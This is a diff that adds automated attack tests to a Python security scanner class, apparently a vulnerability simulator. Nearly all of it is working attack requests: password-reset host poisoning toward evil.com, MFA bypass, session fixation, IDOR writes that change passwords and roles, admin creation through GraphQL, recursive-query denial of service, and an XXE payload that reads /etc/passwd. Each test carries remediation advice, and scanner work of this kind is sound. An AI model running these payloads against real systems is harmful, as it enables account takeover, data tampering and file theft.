@@ -501,6 +501,193 @@ class SimulatorEngine:
                     "Enforce CSRF tokens on all state-changing endpoints; use SameSite=Strict cookies",
                 ))
 
+            #--- Authentication flow exploitation ---
+
+            # Password reset → account takeover chain
+            t0 = time.time()
+            try:
+                # Step 1: Request password reset with host header poisoning
+                reset_resp = await client.make_async_request(
+                    "POST", "/api/auth/password-reset/",
+                    raw_body=b'{"email":"admin@example.com"}',
+                    headers={
+                        "Content-Type": "application/json",
+                        "Host": "evil.com",
+                        "X-Forwarded-Host": "evil.com",
+                    },
+                )
+                reset_code = getattr(reset_resp, "status", 0)
+                reset_body = getattr(reset_resp, "text_content", "").lower()
+
+                if reset_code == 200 and "evil" in reset_body:
+                    st = TestStatus.VULNERABLE
+                    lvl = VulnerabilityLevel.CRITICAL
+                    detail = (
+                        "Account takeover via password reset — host header poisoning accepted, "
+                        "reset link sent to attacker-controlled domain"
+                    )
+                elif reset_code == 200:
+                    # Step 2: Try to confirm reset with predictable token
+                    confirm_resp = await client.make_async_request(
+                        "POST", "/api/auth/password-reset/confirm/",
+                        raw_body=b'{"token":"000000","new_password":"Hacked!2024"}',
+                        headers={"Content-Type": "application/json"},
+                    )
+                    confirm_code = getattr(confirm_resp, "status", 0)
+                    confirm_body = getattr(confirm_resp, "text_content", "").lower()
+                    if confirm_code == 200 and any(
+                        k in confirm_body for k in ["success", "changed", "reset"]
+                    ):
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.CRITICAL
+                        detail = "Account takeover — predictable reset token accepted (000000)"
+                    else:
+                        st, lvl, detail = TestStatus.PASSED, None, (
+                            "Password reset flow not exploitable via host poisoning or weak tokens"
+                        )
+                else:
+                    st, lvl, detail = TestStatus.PASSED, None, (
+                        f"Password reset endpoint returned {reset_code}"
+                    )
+                elapsed = time.time() - t0
+            except Exception as e:
+                elapsed = 0.0
+                st, lvl, detail = TestStatus.ERROR, None, str(e)
+
+            results.append(self._result(
+                simulation_id, "acct-takeover",
+                "Account Takeover — Password Reset Chain",
+                "Host poisoning → predictable token → password change",
+                st, urljoin(config.target_url, "/api/auth/password-reset/"), "POST",
+                lvl, "Host:evil.com + token:000000", None, elapsed, detail,
+                "Use server-configured base URL for reset links; "
+                "use cryptographically random tokens; expire after single use",
+            ))
+
+            # MFA bypass → access protected resource chain
+            t0 = time.time()
+            try:
+                # Step 1: Login without MFA verification
+                login_resp = await client.make_async_request(
+                    "POST", "/api/auth/login/",
+                    raw_body=b'{"username":"probe","password":"probe"}',
+                    headers={"Content-Type": "application/json"},
+                )
+                login_code = getattr(login_resp, "status", 0)
+                login_body = getattr(login_resp, "text_content", "")
+
+                # Extract token if present
+                import json as json_mod
+                token = None
+                if login_code == 200:
+                    try:
+                        login_data = json_mod.loads(login_body)
+                        token = (
+                            login_data.get("token")
+                            or login_data.get("access_token")
+                            or login_data.get("jwt")
+                        )
+                    except Exception:
+                        pass
+
+                if token:
+                    # Step 2: Skip MFA and access protected resource
+                    profile_resp = await client.make_async_request(
+                        "GET", "/api/users/profile/",
+                        headers={"Authorization": f"Bearer {token}"},
+                    )
+                    profile_code = getattr(profile_resp, "status", 0)
+                    profile_body = getattr(profile_resp, "text_content", "").lower()
+
+                    if profile_code == 200 and any(
+                        k in profile_body for k in ["email", "profile", "user_id"]
+                    ):
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.CRITICAL
+                        detail = (
+                            "MFA bypass — accessed protected resource without MFA verification. "
+                            "Login issued token without requiring second factor"
+                        )
+                    elif profile_code in (401, 403):
+                        st, lvl, detail = TestStatus.PASSED, None, (
+                            "Token requires MFA verification before accessing resources"
+                        )
+                    else:
+                        st, lvl, detail = TestStatus.PASSED, None, (
+                            f"MFA chain test — profile returned {profile_code}"
+                        )
+                else:
+                    st, lvl, detail = TestStatus.PASSED, None, (
+                        f"Login returned {login_code} — no token to test MFA bypass"
+                    )
+                elapsed = time.time() - t0
+            except Exception as e:
+                elapsed = 0.0
+                st, lvl, detail = TestStatus.ERROR, None, str(e)
+
+            results.append(self._result(
+                simulation_id, "mfa-bypass-chain",
+                "MFA Bypass — Login Without Second Factor",
+                "Login → skip MFA → access profile",
+                st, urljoin(config.target_url, "/api/auth/login/"), "POST",
+                lvl, None, None, elapsed, detail,
+                "Enforce MFA verification at middleware level; "
+                "mark tokens as 'mfa_pending' until verification completes; "
+                "block access to all protected resources until MFA is confirmed",
+            ))
+
+            # Session fixation → authenticated access chain
+            fixed_session = "ATTACKER_SESSION_" + uuid.uuid4().hex[:8]
+            t0 = time.time()
+            try:
+                # Login with a pre-set session cookie
+                login_resp = await client.make_async_request(
+                    "POST", "/api/auth/login/",
+                    raw_body=b'{"username":"probe","password":"probe"}',
+                    headers={
+                        "Content-Type": "application/json",
+                        "Cookie": f"sessionid={fixed_session}; session={fixed_session}",
+                    },
+                )
+                elapsed = time.time() - t0
+                login_code = getattr(login_resp, "status", 0)
+                set_cookie = (getattr(login_resp, "headers", {}) or {}).get("set-cookie", "")
+
+                if login_code == 200 and fixed_session in set_cookie:
+                    st = TestStatus.VULNERABLE
+                    lvl = VulnerabilityLevel.HIGH
+                    detail = (
+                        "Session fixation confirmed — server accepted attacker's "
+                        "pre-set session ID after authentication"
+                    )
+                elif login_code == 200 and not set_cookie:
+                    st = TestStatus.VULNERABLE
+                    lvl = VulnerabilityLevel.MEDIUM
+                    detail = (
+                        "Possible session fixation — no new session cookie issued after login"
+                    )
+                elif login_code == 200 and fixed_session not in set_cookie:
+                    st, lvl, detail = TestStatus.PASSED, None, (
+                        "Session correctly regenerated after login"
+                    )
+                else:
+                    st, lvl, detail = TestStatus.PASSED, None, (
+                        f"Session fixation test returned {login_code}"
+                    )
+            except Exception as e:
+                elapsed = 0.0
+                st, lvl, detail = TestStatus.ERROR, None, str(e)
+
+            results.append(self._result(
+                simulation_id, "sess-fix-chain",
+                "Session Fixation — Pre-auth to Post-auth",
+                "Set session before login → check if preserved after auth",
+                st, urljoin(config.target_url, "/api/auth/login/"), "POST",
+                lvl, fixed_session, None, elapsed, detail,
+                "Always regenerate session ID on authentication state change; "
+                "invalidate all pre-authentication session data",
+            ))
+
         return results
 
     #--- Penetration Testing ---
@@ -556,7 +743,7 @@ class SimulatorEngine:
                 "Use database-level atomic operations or distributed locks for one-time actions",
             ))
 
-            #--- IDOR — sequential object enumeration ---
+            #--- IDOR — multi-step access control exploitation ---
             idor_endpoints = [
                 ("/api/users/{id}/",          "User profile"),
                 ("/api/orders/{id}/",         "Order details"),
@@ -592,6 +779,219 @@ class SimulatorEngine:
                     st, urljoin(config.target_url, template.replace("{id}", "1")), "GET",
                     lvl, None, None, None, detail,
                     "Enforce object-level authorisation on every endpoint; use UUIDs instead of sequential IDs",
+                ))
+
+            #--- IDOR — cross-user data modification ---
+            idor_modify_targets = [
+                ("/api/users/{id}/", "PUT",
+                 {"email": "attacker@evil.com"},
+                 "Modify another user's email"),
+                ("/api/users/{id}/password/", "PUT",
+                 {"new_password": "Hacked!2024"},
+                 "Change another user's password"),
+                ("/api/orders/{id}/", "PUT",
+                 {"shipping_address": "Attacker St 1"},
+                 "Modify another user's order"),
+                ("/api/orders/{id}/cancel/", "POST",
+                 {}, "Cancel another user's order"),
+                ("/api/users/{id}/role/", "PUT",
+                 {"role": "admin"},
+                 "Escalate another user to admin"),
+            ]
+            for template, method, body, label in idor_modify_targets:
+                for obj_id in ["1", "2", "3"]:
+                    endpoint = template.replace("{id}", obj_id)
+                    t0 = time.time()
+                    try:
+                        resp = await client.make_async_request(
+                            method, endpoint,
+                            json_body=body,
+                            inject_as="json",
+                        )
+                        elapsed = time.time() - t0
+                        code = getattr(resp, "status", 0)
+                        resp_body = getattr(resp, "text_content", "").lower()
+
+                        if code in (200, 201, 204):
+                            change_indicators = [
+                                "updated", "success", "modified", "changed",
+                                "email", "password", "role", "admin",
+                            ]
+                            confirmed = any(k in resp_body for k in change_indicators)
+                            if confirmed:
+                                st = TestStatus.VULNERABLE
+                                lvl = VulnerabilityLevel.CRITICAL
+                                detail = (
+                                    f"IDOR write confirmed — {label} for user ID {obj_id}: "
+                                    f"modification accepted with confirmation"
+                                )
+                            else:
+                                st = TestStatus.VULNERABLE
+                                lvl = VulnerabilityLevel.HIGH
+                                detail = (
+                                    f"IDOR write possible — {label} for user ID {obj_id}: "
+                                    f"{method} returned {code}"
+                                )
+                        elif code in (401, 403):
+                            st, lvl, detail = TestStatus.PASSED, None, (
+                                f"Write access denied ({code}) for {label} ID {obj_id}"
+                            )
+                        elif code == 404:
+                            st, lvl, detail = TestStatus.PASSED, None, (
+                                f"Endpoint not found for {label}"
+                            )
+                        else:
+                            st, lvl, detail = TestStatus.PASSED, None, (
+                                f"Response {code} for IDOR write: {label}"
+                            )
+                    except Exception as e:
+                        elapsed = 0.0
+                        st, lvl, detail = TestStatus.ERROR, None, str(e)
+                        resp = None
+
+                    results.append(self._result(
+                        simulation_id, "idor-write",
+                        "IDOR — Cross-User Data Modification",
+                        f"{label} (ID: {obj_id})",
+                        st, urljoin(config.target_url, endpoint), method,
+                        lvl, str(body), getattr(resp, "status", None) if resp else None,
+                        elapsed, detail,
+                        "Verify resource ownership on every write operation; "
+                        "implement row-level security; log unauthorized modification attempts",
+                    ))
+
+            #--- Privilege escalation chain (register → escalate → access admin) ---
+            t0 = time.time()
+            try:
+                # Step 1: Register a normal user
+                reg_resp = await client.make_async_request(
+                    "POST", "/api/auth/register/",
+                    json_body={
+                        "username": f"escalation_probe_{uuid.uuid4().hex[:8]}",
+                        "email": "probe@attacker.com",
+                        "password": "Probe!2024",
+                        "role": "admin",
+                        "is_admin": True,
+                    },
+                    inject_as="json",
+                )
+                reg_code = getattr(reg_resp, "status", 0)
+                reg_body = getattr(reg_resp, "text_content", "").lower()
+
+                # Step 2: Check if admin role was accepted during registration
+                if reg_code in (200, 201) and any(
+                    k in reg_body for k in ("admin", "role", "token")
+                ):
+                    # Step 3: Try accessing admin endpoint
+                    token = None
+                    if "token" in reg_body:
+                        import json as json_mod
+                        try:
+                            reg_data = json_mod.loads(getattr(reg_resp, "text_content", "{}"))
+                            token = reg_data.get("token") or reg_data.get("access_token")
+                        except Exception:
+                            pass
+
+                    admin_headers = {}
+                    if token:
+                        admin_headers["Authorization"] = f"Bearer {token}"
+
+                    admin_resp = await client.make_async_request(
+                        "GET", "/api/admin/",
+                        headers=admin_headers,
+                    )
+                    admin_code = getattr(admin_resp, "status", 0)
+                    admin_body = getattr(admin_resp, "text_content", "").lower()
+
+                    if admin_code == 200 and any(
+                        k in admin_body for k in ("admin", "dashboard", "users", "config")
+                    ):
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.CRITICAL
+                        detail = (
+                            "Full privilege escalation chain confirmed: "
+                            "Register with role=admin → Access admin panel"
+                        )
+                    else:
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.HIGH
+                        detail = (
+                            "Registration accepted admin role field (mass assignment) "
+                            "but admin access not confirmed"
+                        )
+                else:
+                    st, lvl, detail = TestStatus.PASSED, None, (
+                        "Registration correctly rejected privileged fields or endpoint absent"
+                    )
+                elapsed = time.time() - t0
+            except Exception as e:
+                elapsed = 0.0
+                st, lvl, detail = TestStatus.ERROR, None, str(e)
+
+            results.append(self._result(
+                simulation_id, "priv-chain",
+                "Privilege Escalation Chain",
+                "Register with admin role → Access admin panel",
+                st, urljoin(config.target_url, "/api/auth/register/"), "POST",
+                lvl, "role=admin,is_admin=true", None, elapsed, detail,
+                "Filter all privileged fields during registration; "
+                "assign roles through separate admin-only workflows; "
+                "audit user creation for unexpected privilege assignments",
+            ))
+
+            #--- Horizontal access — parameter pollution ---
+            param_pollution_cases = [
+                ("/api/users/profile/?user_id=1", "GET",
+                 "Parameter pollution: user_id override"),
+                ("/api/users/profile/?id=1", "GET",
+                 "Parameter pollution: id override"),
+                ("/api/users/profile/?account_id=1", "GET",
+                 "Parameter pollution: account_id override"),
+                ("/api/orders/?user_id=1", "GET",
+                 "Parameter pollution: view other user's orders"),
+                ("/api/messages/?recipient_id=1", "GET",
+                 "Parameter pollution: read other user's messages"),
+            ]
+            for endpoint, method, label in param_pollution_cases:
+                t0 = time.time()
+                try:
+                    resp = await client.make_async_request(method, endpoint)
+                    elapsed = time.time() - t0
+                    code = getattr(resp, "status", 0)
+                    body = getattr(resp, "text_content", "").lower()
+
+                    if code in (401, 403):
+                        st, lvl, detail = TestStatus.PASSED, None, (
+                            f"Access denied for {label}"
+                        )
+                    elif code == 200 and any(
+                        k in body for k in ("email", "user_id", "username", "order", "message")
+                    ):
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.HIGH
+                        detail = f"Horizontal access via {label} — other user's data returned"
+                    elif code == 200:
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.MEDIUM
+                        detail = f"Possible horizontal access via {label} — 200 returned"
+                    else:
+                        st, lvl, detail = TestStatus.PASSED, None, (
+                            f"Response {code} for {label}"
+                        )
+                except Exception as e:
+                    elapsed = 0.0
+                    st, lvl, detail = TestStatus.ERROR, None, str(e)
+                    resp = None
+
+                results.append(self._result(
+                    simulation_id, "param-poll",
+                    "Horizontal Access — Parameter Pollution",
+                    label,
+                    st, urljoin(config.target_url, endpoint), method,
+                    lvl, endpoint, getattr(resp, "status", None) if resp else None,
+                    elapsed, detail,
+                    "Always derive user identity from the authenticated session, never from request parameters; "
+                    "ignore user_id/account_id query params in user-facing endpoints",
                 ))
 
             #--- HTTP verb tampering ---
@@ -664,10 +1064,12 @@ class SimulatorEngine:
                 "Pin the expected algorithm server-side; never accept alg from the token header",
             ))
 
-            #--- GraphQL introspection & batch query abuse ---
+            #--- GraphQL introspection & deep exploitation ---
             graphql_endpoints = ["/graphql", "/api/graphql", "/graphql/"]
             introspection_query = '{"query":"{__schema{types{name}}}"}'
             batch_query = '[{"query":"{user(id:1){email}}"}, {"query":"{user(id:2){email}}"}]'
+
+            discovered_gql = []
 
             for gql_endpoint in graphql_endpoints:
                 # Introspection
@@ -685,8 +1087,12 @@ class SimulatorEngine:
                         st = TestStatus.VULNERABLE
                         lvl = VulnerabilityLevel.MEDIUM
                         detail = f"GraphQL introspection enabled at {gql_endpoint} — schema exposed"
+                        discovered_gql.append(gql_endpoint)
                     elif code in (400, 403, 404):
                         st, lvl, detail = TestStatus.PASSED, None, f"GraphQL introspection disabled or endpoint absent ({code})"
+                    elif code == 200:
+                        st, lvl, detail = TestStatus.PASSED, None, f"GraphQL endpoint exists but introspection disabled"
+                        discovered_gql.append(gql_endpoint)
                     else:
                         st, lvl, detail = TestStatus.PASSED, None, f"No GraphQL introspection response ({code})"
                 except Exception as e:
@@ -734,6 +1140,157 @@ class SimulatorEngine:
                     lvl, batch_query, getattr(resp, "status", None) if resp else None,
                     elapsed, detail,
                     "Disable or rate-limit batch queries; enforce per-query complexity limits",
+                ))
+
+            #--- GraphQL mutation chain (introspect → mutate → verify) ---
+            target_gql = discovered_gql[0] if discovered_gql else "/graphql"
+
+            # Step 1: Attempt to create a user via mutation
+            create_mutation = '{"query":"mutation{createUser(input:{username:\\"sim_probe\\",email:\\"probe@evil.com\\",password:\\"Probe!2024\\",role:\\"admin\\"}){id username role}}"}'
+            t0 = time.time()
+            try:
+                resp = await client.make_async_request(
+                    "POST", target_gql,
+                    raw_body=create_mutation.encode(),
+                    headers={"Content-Type": "application/json"},
+                )
+                elapsed = time.time() - t0
+                code = getattr(resp, "status", 0)
+                body = getattr(resp, "text_content", "").lower()
+
+                if code == 200 and any(k in body for k in ["createuser", "id", "admin"]):
+                    st = TestStatus.VULNERABLE
+                    lvl = VulnerabilityLevel.CRITICAL
+                    detail = (
+                        "GraphQL mutation chain — created admin user without auth at "
+                        f"{target_gql}"
+                    )
+                elif code == 200 and "errors" in body and "auth" in body:
+                    st, lvl, detail = TestStatus.PASSED, None, "GraphQL mutation requires authentication"
+                elif code in (401, 403):
+                    st, lvl, detail = TestStatus.PASSED, None, "GraphQL mutations properly protected"
+                else:
+                    st, lvl, detail = TestStatus.PASSED, None, f"GraphQL mutation rejected ({code})"
+            except Exception as e:
+                elapsed = 0.0
+                st, lvl, detail = TestStatus.ERROR, None, str(e)
+                resp = None
+
+            results.append(self._result(
+                simulation_id, "gql-mutation-chain",
+                "GraphQL Mutation Chain — Admin Creation",
+                f"Create admin user via mutation at {target_gql}",
+                st, urljoin(config.target_url, target_gql), "POST",
+                lvl, create_mutation[:80], getattr(resp, "status", None) if resp else None,
+                elapsed, detail,
+                "Require authentication on all mutations; validate role assignments server-side; "
+                "implement mutation-specific rate limits",
+            ))
+
+            # Step 2: Recursive query DoS attempt
+            recursive_query = '{"query":"{user(id:1){posts{author{posts{author{posts{author{posts{author{email}}}}}}}}}}"}'
+            t0 = time.time()
+            try:
+                resp = await client.make_async_request(
+                    "POST", target_gql,
+                    raw_body=recursive_query.encode(),
+                    headers={"Content-Type": "application/json"},
+                )
+                elapsed = time.time() - t0
+                code = getattr(resp, "status", 0)
+                body = getattr(resp, "text_content", "").lower()
+
+                if code == 200 and "data" in body and elapsed > 2.0:
+                    st = TestStatus.VULNERABLE
+                    lvl = VulnerabilityLevel.HIGH
+                    detail = (
+                        f"GraphQL recursive query DoS — 8-level deep query executed "
+                        f"in {elapsed:.1f}s at {target_gql}"
+                    )
+                elif code == 200 and "data" in body:
+                    st = TestStatus.VULNERABLE
+                    lvl = VulnerabilityLevel.MEDIUM
+                    detail = f"GraphQL deep query accepted (no depth limit) at {target_gql}"
+                elif code == 400 and any(k in body for k in ["depth", "complexity", "too deep"]):
+                    st, lvl, detail = TestStatus.PASSED, None, "GraphQL depth/complexity limit enforced"
+                else:
+                    st, lvl, detail = TestStatus.PASSED, None, f"Recursive query rejected ({code})"
+            except Exception as e:
+                elapsed = 0.0
+                st, lvl, detail = TestStatus.ERROR, None, str(e)
+                resp = None
+
+            results.append(self._result(
+                simulation_id, "gql-recursive-dos",
+                "GraphQL Recursive Query DoS",
+                f"8-level deep recursive query at {target_gql}",
+                st, urljoin(config.target_url, target_gql), "POST",
+                lvl, recursive_query[:80], getattr(resp, "status", None) if resp else None,
+                elapsed, detail,
+                "Implement query depth limits (max 3-5 levels); "
+                "set complexity scoring; add query cost analysis; timeout long-running resolvers",
+            ))
+
+            #--- REST API content-type smuggling chain ---
+            # Try to bypass JSON validation by sending XML with XXE
+            smuggle_targets = [
+                ("/api/auth/login/", "Login endpoint"),
+                ("/api/users/", "Users endpoint"),
+                ("/api/users/profile/", "Profile endpoint"),
+            ]
+            xxe_via_content_type = (
+                '<?xml version="1.0"?><!DOCTYPE x [<!ENTITY xxe SYSTEM '
+                '"file:///etc/passwd">]><root><username>&xxe;</username>'
+                '<password>test</password></root>'
+            )
+            for endpoint, label in smuggle_targets:
+                t0 = time.time()
+                try:
+                    resp = await client.make_async_request(
+                        "POST", endpoint,
+                        raw_body=xxe_via_content_type.encode(),
+                        headers={"Content-Type": "application/xml"},
+                    )
+                    elapsed = time.time() - t0
+                    code = getattr(resp, "status", 0)
+                    body = getattr(resp, "text_content", "").lower()
+
+                    if any(k in body for k in ["root:x:", "daemon:x:", "etc/passwd"]):
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.CRITICAL
+                        detail = (
+                            f"Content-type smuggling + XXE — file read via XML on "
+                            f"JSON endpoint {label}"
+                        )
+                    elif code in (200, 201) and "xml" not in body and code != 415:
+                        st = TestStatus.VULNERABLE
+                        lvl = VulnerabilityLevel.MEDIUM
+                        detail = (
+                            f"Content-type confusion — {label} accepted XML payload "
+                            f"on JSON endpoint ({code})"
+                        )
+                    elif code in (400, 415, 422):
+                        st, lvl, detail = TestStatus.PASSED, None, (
+                            f"Content-type strictly enforced on {label} ({code})"
+                        )
+                    else:
+                        st, lvl, detail = TestStatus.PASSED, None, (
+                            f"No content-type confusion on {label} ({code})"
+                        )
+                except Exception as e:
+                    elapsed = 0.0
+                    st, lvl, detail = TestStatus.ERROR, None, str(e)
+                    resp = None
+
+                results.append(self._result(
+                    simulation_id, "ct-smuggle",
+                    "Content-Type Smuggling + XXE",
+                    f"XML with XXE on JSON endpoint: {label}",
+                    st, urljoin(config.target_url, endpoint), "POST",
+                    lvl, xxe_via_content_type[:80], getattr(resp, "status", None) if resp else None,
+                    elapsed, detail,
+                    "Strictly validate Content-Type; reject unexpected formats; "
+                    "disable XML external entities on all parsers",
                 ))
 
             #--- Insecure file download ---
